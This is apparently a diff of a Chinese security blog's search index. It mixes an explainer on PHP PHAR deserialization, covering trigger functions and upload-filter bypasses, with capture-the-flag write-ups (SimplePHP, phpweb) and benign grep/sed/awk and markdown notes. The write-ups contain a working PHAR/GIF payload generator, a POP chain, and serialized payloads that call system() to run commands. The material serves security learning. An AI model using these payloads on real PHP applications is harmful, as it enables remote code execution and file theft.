-这意味着只要有文件操作函数接收 phar:// 协议路径，就会触发 Metadata 的 unserialize()，调用流程图：
-phar://upload/evil.jpg  → phar_stream_open()           // 打开 phar 流    → phar_parse_pharfile()      // 解析 PHAR 文件结构      → phar_parse_metadata()    // 解析 Manifest 中的 Metadata        → php_var_unserialize()  // ← 反序列化 Metadata！          → __wakeup() / __destruct() / ...  // 触发魔术方法            → POP 链执行
-
-触发函数列表以下 PHP 文件操作函数在使用 phar:// 协议时，都会触发反序列化：
-文件存在性检查（常见触发点）：
-
-file_exists() — 最常见的检查函数
-is_file() &#x2F; is_dir() &#x2F; is_link() &#x2F; is_writable() &#x2F; is_readable() &#x2F; is_executable()
-filetype()
-
-文件内容读取：
-
-file_get_contents() — 读取文件内容
-fopen() &#x2F; fread() &#x2F; fgets() 等文件句柄操作
-readfile() — 直接输出文件内容
-file() — 按行读取文件到数组
-parse_ini_file() — 解析 ini 配置文件
-
-文件信息获取：
-
-filesize() &#x2F; filectime() &#x2F; filemtime() &#x2F; fileatime()
-stat() &#x2F; lstat() &#x2F; fstat()
-fileowner() &#x2F; filegroup() &#x2F; fileperms() &#x2F; fileinode()
-
-目录操作：
-
-scandir() &#x2F; opendir() &#x2F; readdir()
-glob()（在某些情况下使用 phar://）
-
-包含与执行：
-
-include &#x2F; include_once &#x2F; require &#x2F; require_once — PHP 语句
-highlight_file() &#x2F; show_source()
-
-写入与删除：
-
-unlink() — 删除文件
-copy() — 复制文件（源路径为目标路径会破坏目标文件）
-rename() — 重命名
-file_put_contents() — 写入内容
-touch() — 修改文件时间
-chmod() &#x2F; chown() &#x2F; chgrp() — 修改权限
-
-图像处理函数（GD 库）：
-
-getimagesize() &#x2F; getimagesizefromstring()
-exif_thumbnail() &#x2F; exif_read_data()
-imageloadfont() &#x2F; imagecreatefromgif() &#x2F; imagecreatefrompng() &#x2F; imagecreatefromjpeg()
-
-其他：
-
-md5_file() &#x2F; sha1_file() &#x2F; hash_file() — 计算文件哈希
-finfo-&gt;file() — 检测文件 MIME 类型
-mime_content_type()
-
-利用条件成功利用 PHAR 反序列化需要满足：
-
-存在文件操作函数调用：目标代码中有以上任意一个函数，且其参数部分可控
-phar:// 协议未被禁用：stream_wrapper 中 phar 可用（默认启用）
-能够上传 PHAR 文件：需要将构造好的 PHAR 文件存入目标服务器（任意目录），或者通过其他方式控制目标文件系统路径
-PHP 版本较旧：PHP 8.0 之后对 phar:// 协议的使用有限制（下面详述）
-
-五、利用场景分析场景一：文件包含 + 文件上传// 存在文件包含$file = $_GET[&#x27;file&#x27;];include($file);  // 可以用 phar:// 触发// 存在文件上传，只检查后缀move_uploaded_file($_FILES[&#x27;file&#x27;][&#x27;tmp_name&#x27;], &#x27;upload/&#x27; . $_FILES[&#x27;file&#x27;][&#x27;name&#x27;]);
-
-上传名为 payload.jpg 的 PHAR 文件后，访问：
-http://target/index.php?file=phar://upload/payload.jpg
-
-触发流程：include(&#39;phar://upload/payload.jpg&#39;) → PHAR 解析 → Metadata 反序列化 → __destruct() 执行。
-场景二：file_exists() 检查// 代码中不存在 unserialize，也没有文件包含if (file_exists($filename)) &#123;  // phar:// 触发反序列化    echo &quot;File found&quot;;&#125;
-
-这种情况下代码看起来人畜无害，但攻击者只需找到任意文件上传点上传 PHAR 文件，通过 file_exists() 等简单函数就能触发反序列化。
-场景三：GD 库图像处理// 图像上传后检查合法性$size = getimagesize($uploaded_file);  // 同时触发 phar 反序列化// 或$im = imagecreatefromjpeg($uploaded_file);
-
-上传构造好的 PHAR&#x2F;JPEG 混合文件即可触发。注意：这里 getimagesize() 既是触发函数，又是绕过目标（文件须符合图片格式），属于典型的双重利用。
-六、绕过技巧总结1. 协议可用性绕过部分 PHP 配置会禁用某些协议，但 phar:// 默认一直可用。在 open_basedir 或 disable_functions 限制下尝试：
-// 其他支持 PHAR 的协议变体phar://compress.zlib://phar://compress.bzip2://phar://php://filter/resource=phar://
-
-2. 签名绕过部分 PHP 版本在解析 PHAR 时，如果文件末尾不符合签名格式，会直接报错。但是对于 phar 内容完全可控 的场景，重新计算签名即可。
-另一种做法是利用 Phar::stopBuffering() 前主动设置签名类型：
-$phar-&gt;setSignatureAlgorithm(Phar::SHA1);
-
-3. 文件上传限制绕过
-
-
-服务端检查
-绕过方法
-
-
-
-只检查后缀
-Stub 中添加图片头即可
-
-
-检查 MIME
-修改 Content-Type: image&#x2F;jpeg
-
-
-getimagesize() 检查
-使用真实图片头 + PHAR 拼接（需精确拼接）
-
-
-exif_imagetype() 检查
-同上，需有效图像头
-
-
-文件内容长度限制
-缩小 PHAR 文件体积（只保留一个空文件）
-
-
-文件名 hash 后不可预测
-仍需找到信息泄露或其他途径获取路径
-
-
-4. PHP 版本限制
-
-
-PHP 版本
-PHAR 反序列化状态
-
-
-
-5.3 - 7.x
-完全可用，默认触发
-
-
-8.0 - 8.3
-仍然可用，部分函数有参数校验增强
-
-
-8.0+ (特定修复)
-unlink() 等写入型函数限制了 phar:// 路径的传入
-
-
-七、总结PHAR 反序列化漏洞的发现改变了 PHP 安全领域对反序列化的认知。在传统的反序列化漏洞中，开发者知道要警惕 unserialize() 函数；而 PHAR 反序列化的威胁在于，它通过 phar:// 协议将反序列化”隐藏”在了 file_exists()、getimagesize() 等看似无害的文件操作函数中。
-核心要点：
-
-PHAR 文件的 Metadata 字段会在 phar:// 协议解析时被自动反序列化
-触发函数极其广泛（文件操作、图像处理、包含加载等多达 60+ 个函数）
-上传接口 + phar:&#x2F;&#x2F; 协议 &#x3D; 反序列化漏洞，即使代码中没有显式的 unserialize()
-Stub 的灵活构造使 PHAR 文件可以伪装成任意格式
-构造 PHAR 文件的四个必要部分：Stub、Metadata（恶意对象）、至少一个文件、有效签名
+    <title>linux三剑客</title>
+    <url>/2026/03/25/linux%E4%B8%89%E5%89%91%E5%AE%A2/</url>
+    <content><![CDATA[一. grep —— 文本搜索工具作用：根据正则表达式或固定字符串，从文件或标准输入中过滤出匹配的行。基本语法:grep [选项] PATTERN [文件…]常用选项：-i：忽略大小写r：递归搜索目录中的文件-v：反向匹配，显示不包含匹配的行-n：显示匹配行的行号-l：仅列出包含匹配的文件名常用场景：1.搜索日志中的错误信息2.从配置文件中查找特定设置3.结合管道过滤其他命令的输出常见用法：
+grep “error” app.log          # 在文件中搜索包含 error 的行
+grep -i “warning” app.log     # 忽略大小写
+grep -r “TODO” .&#x2F;src          # 递归搜索目录下所有文件
+grep -E “error|fail” log      # 使用扩展正则匹配多个模式
+
+二. sed —— 流编辑器作用：非交互式地对文本进行增、删、改、查等编辑操作，尤其适合脚本中批量处理文本。基本语法：sed [选项] ‘命令’ 文件常用选项：-e：添加执行的脚本-i：直接修改文件-n：取消默认输出常用命令：s&#x2F;regexp&#x2F;replacement&#x2F;g：替换匹配的文本d：删除匹配的行p：打印匹配的行常用场景：1.替换文件中的文本2.删除空行或指定行3.在指定行前&#x2F;后插入内容在文本中插入或添加内容:1. 在指定行前插入（i）sed &#x27;3 i\这是插入的内容&#x27; file.txt   # 在第3行前插入一行sed &#x27;/pattern/ i\内容&#x27; file.txt     # 在匹配到的行前插入
+2. 在指定行后追加（a）sed &#x27;3 a\这是追加的内容&#x27; file.txt   # 在第3行后追加一行sed &#x27;/pattern/ a\内容&#x27; file.txt     # 在匹配到的行后追加
+3. 在文件末尾追加sed &#x27;$ a\最后一行追加的内容&#x27; file.txt
+4. 在文件开头插入sed &#x27;1 i\第一行插入的内容&#x27; file.txt
+常见用法：
+sed ‘s&#x2F;old&#x2F;new&#x2F;g’ file.txt     # 将所有 old 替换为 new（打印到终端）
+sed -i ‘s&#x2F;old&#x2F;new&#x2F;g’ file.txt  # 直接修改文件（-i 参数）
+sed ‘&#x2F;^$&#x2F;d’ file.txt           # 删除空行
+sed -n ‘5,10p’ file.txt        # 打印第5到10行
+
+三. awk —— 文本处理与报告生成工具作用：一种强大的编程语言，擅长按列处理结构化文本，支持条件判断、循环、数组和格式化输出。基本语法：awk ‘脚本’ 文件常用选项：-F：指定字段分隔符常用内置变量：1.NR：记录的行号2.NF：字段的个数3.$0：当前行的全部文本4.$n：第n个字段常用场景：1.提取日志中的特定字段（如 IP、时间）2.对数据进行求和、统计3.将非结构化文本整理成报表常见用法：
+awk ‘{print $1}’ file.txt      # 打印每行的第一列（默认以空格&#x2F;制表符分隔）
+awk ‘$3 &gt; 100 {print $1, $2}’ data.txt    （第三列大于100时打印前两列）
+awk -F’,’ ‘{sum+&#x3D;$2} END {print sum}’ data.csv    （对CSV文件第二列求和）
+awk ‘&#x2F;example&#x2F; {print NR, $0}’ filename.txt（打印包含”example”的行的行号和内容）
 
 ]]></content>
       <tags>
-        <tag>反序列化</tag>
-        <tag>PHP安全</tag>
-        <tag>PHAR</tag>
-        <tag>文件上传</tag>
+        <tag>linux</tag>
       </tags>
   </entry>
   <entry>
-    <title>[SWPUCTF 2018]SimplePHP(Phar反序列化)</title>
-    <url>/2026/05/19/%5BSWPUCTF%202018%5DSimplePHP,par%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/</url>
-    <content><![CDATA[题目入口打开题目是一个 Bootstrap 导航栏，有三个页面：首页、查看文件、上传文件。页面底部有一个注释 &lt;!--flag is in f1ag.php--&gt;，提示 flag 在 f1ag.php 中。
-查看文件的链接是 file.php?file=，参数为空，猜测存在文件包含漏洞。
-源码审计先尝试直接读 file.php 的源码，在 ?file=file.php 中看到它引入了 function.php 和 class.php：
-// file.phpinclude &#x27;function.php&#x27;;include &#x27;class.php&#x27;;ini_set(&#x27;open_basedir&#x27;,&#x27;/var/www/html/&#x27;);$file = $_GET[&quot;file&quot;] ? $_GET[&#x27;file&#x27;] : &quot;&quot;;if(empty($file)) &#123;    echo &quot;&lt;h2&gt;There is no file to show!&lt;h2/&gt;&quot;;&#125;$show = new Show();if(file_exists($file)) &#123;    $show-&gt;source = $file;    $show-&gt;_show();&#125; else if (!empty($file))&#123;    die(&#x27;file doesn\&#x27;t exists.&#x27;);&#125;
+    <title>[网鼎杯 2020 朱雀组]phpweb(反序列化+linux命令执行)</title>
+    <url>/2026/06/05/%5B%E7%BD%91%E9%BC%8E%E6%9D%AF%202020%20%E6%9C%B1%E9%9B%80%E7%BB%84%5Dphpweb(%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96+linux%E5%91%BD%E4%BB%A4%E6%9F%A5%E8%AF%A2)/</url>
+    <content><![CDATA[访问题目地址，看到一个简单的页面，背景图，以及一段 JavaScript 代码，页面会在 5 秒后自动提交一个表单。
+页面分析抓包查看源码
+页面会自动提交 func=date 和 p=Y-m-d h:i:s a 两个参数，返回当前时间。这刚好和data(“Y-m-d h:i:s a”)格式一致，所以猜测func是一个函数，p是函数的参数
+源码获取尝试用 highlight_file 函数读取源码：
+POST: func=highlight_file&amp;p=index.php
 
-核心逻辑：通过 Show 对象的 _show() 方法来展示文件。继续读 class.php：
-// class.phpclass C1e4r&#123;    public $test;    public $str;    public function __construct($name)    &#123;        $this-&gt;str = $name;    &#125;    public function __destruct()    &#123;        $this-&gt;test = $this-&gt;str;        echo $this-&gt;test;    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file)    &#123;        $this-&gt;source = $file;   //$this-&gt;source = phar://phar.jpg        echo $this-&gt;source;    &#125;    public function __toString()    &#123;        $content = $this-&gt;str[&#x27;str&#x27;]-&gt;source;        return $content;    &#125;    public function __set($key,$value)    &#123;        $this-&gt;$key = $value;    &#125;    public function _show()    &#123;        if(preg_match(&#x27;/http|https|file:|gopher|dict|\.\.|f1ag/i&#x27;,$this-&gt;source)) &#123;            die(&#x27;hacker!&#x27;);        &#125; else &#123;            highlight_file($this-&gt;source);        &#125;    &#125;    public function __wakeup()    &#123;        if(preg_match(&quot;/http|https|file:|gopher|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker~&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $file;    public $params;    public function __construct()    &#123;        $this-&gt;params = array();    &#125;    public function __get($key)    &#123;        return $this-&gt;get($key);    &#125;    public function get($key)    &#123;        if(isset($this-&gt;params[$key])) &#123;            $value = $this-&gt;params[$key];        &#125; else &#123;            $value = &quot;index.php&quot;;        &#125;        return $this-&gt;file_get($value);    &#125;    public function file_get($value)    &#123;        $text = base64_encode(file_get_contents($value));        return $text;    &#125;&#125;
+成功获取到完整源码
+&lt;?php$disable_fun = array(    &quot;exec&quot;,&quot;shell_exec&quot;,&quot;system&quot;,&quot;passthru&quot;,&quot;proc_open&quot;,&quot;show_source&quot;,&quot;phpinfo&quot;,    &quot;popen&quot;,&quot;dl&quot;,&quot;eval&quot;,&quot;proc_terminate&quot;,&quot;touch&quot;,&quot;escapeshellcmd&quot;,&quot;escapeshellarg&quot;,    &quot;assert&quot;,&quot;substr_replace&quot;,&quot;call_user_func_array&quot;,&quot;call_user_func&quot;,&quot;array_filter&quot;,    &quot;array_walk&quot;,&quot;array_map&quot;,&quot;registregister_shutdown_function&quot;,&quot;register_tick_function&quot;,    &quot;filter_var&quot;,&quot;filter_var_array&quot;,&quot;uasort&quot;,&quot;uksort&quot;,&quot;array_reduce&quot;,&quot;array_walk&quot;,    &quot;array_walk_recursive&quot;,&quot;pcntl_exec&quot;,&quot;fopen&quot;,&quot;fwrite&quot;,&quot;file_put_contents&quot;);function gettime($func, $p) &#123;    $result = call_user_func($func, $p);    $a = gettype($result);    if ($a == &quot;string&quot;) &#123;        return $result;    &#125; else &#123;        return &quot;&quot;;    &#125;&#125;class Test &#123;    var $p = &quot;Y-m-d h:i:s a&quot;;    var $func = &quot;date&quot;;    function __destruct() &#123;        if ($this-&gt;func != &quot;&quot;) &#123;            echo gettime($this-&gt;func, $this-&gt;p);        &#125;    &#125;&#125;$func = $_REQUEST[&quot;func&quot;];$p = $_REQUEST[&quot;p&quot;];if ($func != null) &#123;    $func = strtolower($func);    if (!in_array($func, $disable_fun)) &#123;        echo gettime($func, $p);    &#125; else &#123;        die(&quot;Hacker...&quot;);    &#125;&#125;?&gt;
 
-再看看 function.php 中的上传逻辑：
-// function.php 核心逻辑function upload_file_do() &#123;    global $_FILES;    $filename = md5($_FILES[&quot;file&quot;][&quot;name&quot;].$_SERVER[&quot;REMOTE_ADDR&quot;]).&quot;.jpg&quot;;    move_uploaded_file($_FILES[&quot;file&quot;][&quot;tmp_name&quot;],&quot;upload/&quot; . $filename);&#125;function upload_file_check() &#123;    $allowed_types = array(&quot;gif&quot;,&quot;jpeg&quot;,&quot;jpg&quot;,&quot;png&quot;);    $temp = explode(&quot;.&quot;,$_FILES[&quot;file&quot;][&quot;name&quot;]);    $extension = end($temp);    if(in_array($extension,$allowed_types)) &#123;        return true;    &#125;    // ...&#125;
+代码审计漏洞点1：call_user_func 动态调用gettime() 函数使用 call_user_func($func, $p) 动态调用任意函数，仅对第一个参数 $func 做黑名单过滤。这本身就存在风险，但由于黑名单的存在，直接传 system, exec 等会被拦截。
+漏洞点2：Test 类的 __destruct 魔术方法Test 类的析构方法 __destruct() 会调用 gettime($this-&gt;func, $this-&gt;p)，注意这里没有黑名单检查！
+function __destruct() &#123;    if ($this-&gt;func != &quot;&quot;) &#123;        echo gettime($this-&gt;func, $this-&gt;p);  // 无黑名单检查！    &#125;&#125;
 
-代码分析
-_show() 方法的过滤：正则 /http|https|file:|gopher|dict|\.\.|f1ag/i 阻止了直接读取 f1ag.php，常规的 php://filter 伪协议也会因为 file_exists() 检查失败而无法使用。
+漏洞点3：unserialize 不在黑名单中检查 $disable_fun 黑名单数组，发现 unserialize 函数并没有被禁用！
+利用思路
+通过 unserialize 函数（不在黑名单中）触发反序列化
+构造一个序列化的 Test 对象，将 $func 设为 system，$p 设为要执行的命令
+对象生命周期结束时会调用 __destruct()，从而绕过黑名单执行任意命令
 
-__construct 中的注释：//$this-&gt;source = phar://phar.jpg，强烈暗示了 Phar 协议的方向。
+利用链index.php(接收func=unserialize&amp;p=序列化payload)  → call_user_func(&quot;unserialize&quot;, $payload)       // 反序列化，创建Test对象    → Test::__destruct()                            // 对象析构      → gettime($this-&gt;func, $this-&gt;p)              // 绕过黑名单        → call_user_func(&quot;system&quot;, &quot;cat /tmp/flagoefiu4r93&quot;)  // RCE！
 
-Test 类中的 file_get()：直接调用 file_get_contents() 读取任意文件并用 base64_encode() 返回，没有任何过滤，是整个攻击链的终点。
+解题过程第1步：确认反序列化可用先执行一个简单的 ls 命令验证反序列化RCE是否可用：
+POST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:2:&quot;ls&quot;;&#125;
 
-上传限制：只检查后缀名，不检查文件内容，可以上传任意内容的 .jpg &#x2F; .gif &#x2F; .png 文件。这正好可以上传 Phar 文件。
-
-文件名规律：md5(原始文件名 . 客户端IP) . &quot;.jpg&quot;，可预测。
-
-
-POP 链分析从终点往起点倒推：
-
-
-
-步骤
-方法
-触发条件
-作用
+成功执行！目录下存在index.php和bg.jpg文件
+第2步：查找flag文件使用 find 命令搜索 flag 文件：
+POST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:18:&quot;find / -name flag*&quot;;&#125;
 
 
-
-终点
-Test::file_get()
-__get() 调用
-读取任意文件，base64 返回
-
-
-4
-Test::__get(&#39;source&#39;)
-访问不存在的 source 属性
-调用 get(&#39;source&#39;)，$params[&#39;source&#39;] 设为目标文件
-
-
-3
-Show::__toString()
-对象被当作字符串
-$this-&gt;str[&#39;str&#39;]-&gt;source 触发 Test 的 __get
-
-
-2
-C1e4r::__destruct()
-对象销毁
-echo $this-&gt;test 触发 Show 的 __toString
-
-
-起点
-Phar 反序列化
-phar:// 协议解析
-触发 __destruct 启动整条链
-
-
-完整调用链：
-phar://upload/xxx.jpg  → 反序列化 C1e4r 对象  → 销毁时调用 C1e4r::__destruct()  → echo Show 对象 触发 Show::__toString()  → $this-&gt;str[&#x27;str&#x27;]-&gt;source 触发 Test::__get(&#x27;source&#x27;)  → Test::get(&#x27;source&#x27;) 调用 file_get(&#x27;/var/www/html/f1ag.php&#x27;)  → base64_encode(file_get_contents(&#x27;f1ag.php&#x27;))  → 输出 base64 编码的源码
-
-构造 Payload&lt;?phpclass C1e4r&#123;    public $test;    public $str;&#125;class Show&#123;    public $source;    public $str;&#125;class Test&#123;    public $file;    public $params;&#125;// 搭建 POP 链$test = new Test();$test-&gt;params = array(&#x27;source&#x27; =&gt; &#x27;/var/www/html/f1ag.php&#x27;);$show = new Show();$show-&gt;str = array(&#x27;str&#x27; =&gt; $test);$c1e4r = new C1e4r();$c1e4r-&gt;str = $show;// 创建 Phar 文件，伪装成 GIF@unlink(&quot;payload.phar&quot;);@unlink(&quot;payload.jpg&quot;);$phar = new Phar(&quot;payload.phar&quot;);$phar-&gt;startBuffering();$phar-&gt;setStub(&quot;GIF89a&lt;?php __HALT_COMPILER(); ?&gt;&quot;);$phar-&gt;setMetadata($c1e4r);$phar-&gt;addFromString(&quot;test.txt&quot;, &quot;test&quot;);$phar-&gt;stopBuffering();rename(&quot;payload.phar&quot;, &quot;payload.jpg&quot;);
-
-运行前需要关闭 phar.readonly：
-php -d phar.readonly=0 gen_phar.php
-
-利用过程
-上传 payload.jpg（后缀 .jpg 通过扩展名检查），上传后文件路径为 upload/md5(payload.jpg + IP).jpg
-
-通过 file.php?file=phar://upload/&lt;hash&gt;.jpg 触发 Phar 反序列化
-
-POP 链自动执行，页面返回 f1ag.php 的 base64 编码内容
-
-解码得到 flag：
-
-
-PD9waHAgDQoJLy8kYSA9ICdmbGFnezcyODkzNmNiLWUxMTUtNDIyOS1iOTliLTE3ODFjNzc2NDdiMn0nOw0KID8+DQoNCg==
-
-解码后：
-&lt;?php//$a = &#x27;flag&#123;728936cb-e115-4229-b99b-1781c77647b2&#125;&#x27;;?&gt;
-
-总结这道题考察的知识点：
-
-PHP 文件包含漏洞与常见过滤的绕过
-Phar 反序列化的原理与利用条件（phar:// 协议 + file_exists 等文件操作函数触发）
-
-以下文件传入phar://任何文件 可以触发phar反序列化文件存在性检查​​  file_exists(), is_file(), is_dir(), stat() ​​文件内容读取​​  file_get_contents(), fopen(), readfile() ​​文件信息获取​​ filesize(), filectime(), filemtime() ​​目录操作​​ fileatime(), scandir(), opendir() ​​其他文件操作​​ unlink(), copy()
-
-POP 链的构造思想——从危险函数（file_get_contents）倒推，利用各种魔术方法（__destruct → __toString → __get）串联调用链
-上传功能的扩展名绕过（黑名单不严 + 内容不检查）
-
-Phar 反序列化的关键在于：只要有一个能操作文件的函数（file_exists、file_get_contents、include 等）的参数可控，且 Phar 文件能被上传到服务器，就能触发反序列化漏洞。
+找到flag路径为 /tmp/flagoefiu4r93。
+第3步：读取flagPOST: func=unserialize&amp;p=O:4:&quot;Test&quot;:2:&#123;s:4:&quot;func&quot;;s:6:&quot;system&quot;;s:1:&quot;p&quot;;s:22:&quot;cat /tmp/flagoefiu4r93&quot;;&#125;
+成功找到flag
 ]]></content>
       <tags>
-        <tag>解题wp</tag>
         <tag>反序列化</tag>
+        <tag>命令执行</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>awk脚本的语法</title>
+    <url>/2026/03/25/awk%E8%84%9A%E6%9C%AC%E7%9A%84%E8%AF%AD%E6%B3%95/</url>
+    <content><![CDATA[如何调用脚本一. 使用 -f 选项运行脚本将 awk 命令写入一个文本文件（例如 my.awk），然后用 -f 调用：awk -f my.awk 输入文件1 [输入文件2 ...]
+示例脚本 my.awk:BEGIN &#123; print &quot;开始处理&quot; &#125;&#123; print &quot;行号:&quot; NR, &quot;内容:&quot; $0 &#125;END &#123; print &quot;处理完成&quot; &#125;
+运行：awk -f my.awk data.txt
+二. 让 awk 脚本直接可执行（shebang）在脚本文件的第一行添加 #!&#x2F;usr&#x2F;bin&#x2F;awk -f，然后赋予执行权限。示例脚本 count.awk：#!/usr/bin/awk -f# 统计非空行数量BEGIN &#123; count = 0 &#125;NF &gt; 0 &#123; count++ &#125;END &#123; print &quot;非空行数:&quot;, count &#125;
+赋予权限并运行：chmod +x count.awk./count.awk data.txt
+注意：shebang 中 awk 的路径是 &#x2F;usr&#x2F;bin&#x2F;awk，也可用 #!&#x2F;usr&#x2F;bin&#x2F;env awk -f 以增强可移植性。三. 在脚本中处理多个文件awk -f script.awk file1.txt file2.txt
+
+四. 向脚本传递变量使用 -v 选项可以在脚本执行前定义变量：awk -f script.awk -v threshold=100 data.txt
+脚本内可直接使用 threshold。五. 结合其他选项
+指定字段分隔符：awk -F, -f script.awk data.csv
+使用多个脚本文件：可以多次使用 -f，如 awk -f common.awk -f main.awk data.txt
+
+六.调试与注意事项
+语法检查：可用 awk -f script.awk –source ‘BEGIN{exit}’ 简单检查，或使用 gawk –lint -f script.awk。
+脚本中的注释：以 # 开头，直到行末。
+换行与分号：语句之间可用分号分隔，也可换行。
+函数定义：支持自定义函数，放在脚本中适当位置。
+
+awk脚本的结构和语法一.脚本的基本结构BEGIN &#123; 初始化操作 &#125;            # 在处理任何输入行之前执行/正则/ &#123; 匹配时执行的动作 &#125;     # 匹配正则的行条件表达式 &#123; 动作 &#125;             # 条件为真时执行END &#123; 汇总操作 &#125;               # 所有输入行处理完后执行
+示例：BEGIN &#123; FS=&quot;:&quot;; print &quot;开始处理&quot; &#125;$3 &gt;= 1000 &#123; print $1, $3 &#125;END &#123; print &quot;处理完成&quot; &#125;
+二.变量与内置变量内置变量（部分）
+
+
+变量
+含义
+
+
+
+$0
+当前整行
+
+
+$n
+第n个字段
+
+
+NF
+当前行字段数
+
+
+NR
+当前行号（所有文件累计）
+
+
+FNR
+当前文件内行号
+
+
+FS
+输入字段分隔符（默认空格或制表符）
+
+
+OFS
+输出字段分隔符（默认空格）
+
+
+RS
+输入记录分隔符（默认换行）
+
+
+ORS
+输出记录分隔符（默认换行）
+
+
+ARGC, ARGV
+命令行参数数组
+
+
+FILENAME
+当前输入文件名
+
+
+三.用户自定义变量变量名由字母、数字、下划线组成，区分大小写，无需显式声明，默认值为空字符串或0。BEGIN &#123; count = 0 &#125;&#123; count++ &#125;END &#123; print &quot;总行数:&quot;, count &#125;
+运算符
+算术：+、 -、 *、 &#x2F;、 %、 ^（^ 为乘方）
+
+字符串连接：空格, “a” “b” 得 “ab”
+
+赋值：&#x3D;、 +&#x3D;、 -&#x3D;、 *&#x3D;、 &#x2F;&#x3D;、 %&#x3D;、 ^&#x3D;
+
+比较：&#x3D;&#x3D;、 !&#x3D;、 &gt;、 &lt;、 &gt;&#x3D;、 &lt;&#x3D;（字符串比较按字典序）
+
+逻辑：&amp;&amp;、||、!
+
+三元：条件 ? 表达式1 : 表达式2
+
+
+四.控制语句if-elseif (条件) &#123;    语句&#125; else if (条件) &#123;    语句&#125; else &#123;    语句&#125;
+while&#x2F;do-whilewhile (条件) 语句do 语句 while (条件)
+for循环for (初始化; 条件; 迭代) 语句for (i in 数组) 语句   # 遍历数组下标
+未完待续
+]]></content>
+      <tags>
+        <tag>linux</tag>
       </tags>
   </entry>
   <entry>
@@ -2292,354 +2673,241 @@ url_for.__globals__ 直通 Flask 模块全局变量
       </tags>
   </entry>
   <entry>
-    <title>[网鼎杯 2020 朱雀组]phpweb(反序列化+linux命令执行)</title>
-    <url>/2026/06/05/%5B%E7%BD%91%E9%BC%8E%E6%9D%AF%202020%20%E6%9C%B1%E9%9B%80%E7%BB%84%5Dphpweb(%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96+linux%E5%91%BD%E4%BB%A4%E6%9F%A5%E8%AF%A2)/</url>
-    <content><![CDATA[访问题目地址，看到一个简单的页面，背景图，以及一段 JavaScript 代码，页面会在 5 秒后自动提交一个表单。
-页面分析抓包查看源码
-页面会自动提交 func=date 和 p=Y-m-d h:i:s a 两个参数，返回当前时间。这刚好和data(“Y-m-d h:i:s a”)格式一致，所以猜测func是一个函数，p是函数的参数
-源码获取尝试用 highlight_file 函数读取源码：
-POST: func=highlight_file&amp;p=index.php
+    <title>markdown语法</title>
+    <url>/2026/03/28/markdown%E8%AF%AD%E6%B3%95/</url>
+    <content><![CDATA[一.Markdown标题语法要创建标题，请在单词或短语前面添加井号 (#) 。# 的数量代表了标题的级别。
+#一级标题##二级标题###三级标题####四级标题
+二.Markdownd段落语法创建段落，要使用空白行将一行或多行文本进行分隔。
+段落a
+段落b
+段落c
 
-成功获取到完整源码
-&lt;?php$disable_fun = array(    &quot;exec&quot;,&quot;shell_exec&quot;,&quot;system&quot;,&quot;passthru&quot;,&quot;proc_open&quot;,&quot;show_source&quot;,&quot;phpinfo&quot;,    &quot;popen&quot;,&quot;dl&quot;,&quot;eval&quot;,&quot;proc_terminate&quot;,&quot;touch&quot;,&quot;escapeshellcmd&quot;,&quot;escapeshellarg&quot;,    &quot;assert&quot;,&quot;substr_replace&quot;,&quot;call_user_func_array&quot;,&quot;call_user_func&quot;,&quot;array_filter&quot;,    &quot;array_walk&quot;,&quot;array_map&quot;,&quot;registregister_shutdown_function&quot;,&quot;register_tick_function&quot;,    &quot;filter_var&quot;,&quot;filter_var_array&quot;,&quot;uasort&quot;,&quot;uksort&quot;,&quot;array_reduce&quot;,&quot;array_walk&quot;,    &quot;array_walk_recursive&quot;,&quot;pcntl_exec&quot;,&quot;fopen&quot;,&quot;fwrite&quot;,&quot;file_put_contents&quot;);function gettime($func, $p) &#123;    $result = call_user_func($func, $p);    $a = gettype($result);    if ($a == &quot;string&quot;) &#123;        return $result;    &#125; else &#123;        return &quot;&quot;;    &#125;&#125;class Test &#123;    var $p = &quot;Y-m-d h:i:s a&quot;;    var $func = &quot;date&quot;;    function __destruct() &#123;        if ($this-&gt;func != &quot;&quot;) &#123;            echo gettime($this-&gt;func, $this-&gt;p);        &#125;    &#125;&#125;$func = $_REQUEST[&quot;func&quot;];$p = $_REQUEST[&quot;p&quot;];if ($func != null) &#123;    $func = strtolower($func);    if (!in_array($func, $disable_fun)) &#123;        echo gettime($func, $p);    &#125; else &#123;        die(&quot;Hacker...&quot;);    &#125;&#125;?&gt;
+注意：（不要用空格或制表符（ tabs）缩进段落。）三.Markdown的换行语法在一行的末尾添加两个或多个空格，然后按回车键,即可创建一个换行。（为了兼容性，可以在行尾添加“结尾空格”或 HTML 的 &lt;br&gt; 标签来实现换行。）
 
-代码审计漏洞点1：call_user_func 动态调用gettime() 函数使用 call_user_func($func, $p) 动态调用任意函数，仅对第一个参数 $func 做黑名单过滤。这本身就存在风险，但由于黑名单的存在，直接传 system, exec 等会被拦截。
-漏洞点2：Test 类的 __destruct 魔术方法Test 类的析构方法 __destruct() 会调用 gettime($this-&gt;func, $this-&gt;p)，注意这里没有黑名单检查！
-function __destruct() &#123;    if ($this-&gt;func != &quot;&quot;) &#123;        echo gettime($this-&gt;func, $this-&gt;p);  // 无黑名单检查！    &#125;&#125;
-
-漏洞点3：unserialize 不在黑名单中检查 $disable_fun 黑名单数组，发现 unserialize 函数并没有被禁用！
-利用思路
-通过 unserialize 函数（不在黑名单中）触发反序列化
-构造一个序列化的 Test 对象，将 $func 设为 system，$p 设为要执行的命令
-对象生命周期结束时会调用 __destruct()，从而绕过黑名单执行任意命令
-
-利用链index.php(接收func=unserialize&amp;p=序列化payload)  → call_user_func(&quot;unserialize&quot;, $payload)       // 反序列化，创建Test对象    → Test::__destruct()                            // 对象析构      → gettime($this-&gt;func, $this-&gt;p)              // 绕过黑名单        → call_user_func(&quot;system&quot;, &quot;cat /tmp/flagoefiu4r93&quot;)  // RCE！
-
-解题过程第1步：确认反序列化可用先执行一个简单的 ls 命令验证反序列化RCE是否可用：
